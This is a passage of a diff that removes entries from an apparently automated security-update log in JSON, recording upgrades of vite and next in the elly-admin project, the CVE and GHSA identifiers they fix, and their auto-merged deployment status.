-          "deployStatus": "AUTO_MERGED_DEPLOYED"
-        },
-        {
-          "projectId": "elly-admin",
-          "projectName": "elly-admin",
-          "packageName": "vite",
-          "fromVersion": "8.3.2",
-          "toSafeVersion": "8.3.3",
-          "cveIds": [
-            "CVE-2026-112942",
-            "CVE-2026-112943",
-            "CVE-2026-112944",
-            "CVE-2026-112946",
-            "CVE-2026-112947",
-            "CVE-2026-112945"
-          ],
-          "commitRef": "fix(security): auto-merge verified vite from 8.3.2 to 8.3.3",
-          "deployStatus": "AUTO_MERGED_DEPLOYED"
-        },
-        {
-          "projectId": "elly-admin",
-          "projectName": "elly-admin",
-          "packageName": "next",
-          "fromVersion": "16.3.8",
-          "toSafeVersion": "16.4.1",
-          "cveIds": [
-            "GHSA-2464-fhr4-w9xw",
-            "GHSA-673q-mjm6-r5xr",
-            "CVE-2026-94482"
-          ],
-          "commitRef": "fix(security): auto-merge verified next from 16.3.8 to 16.4.1",
           "deployStatus": "AUTO_MERGED_DEPLOYED"
         }
       ]
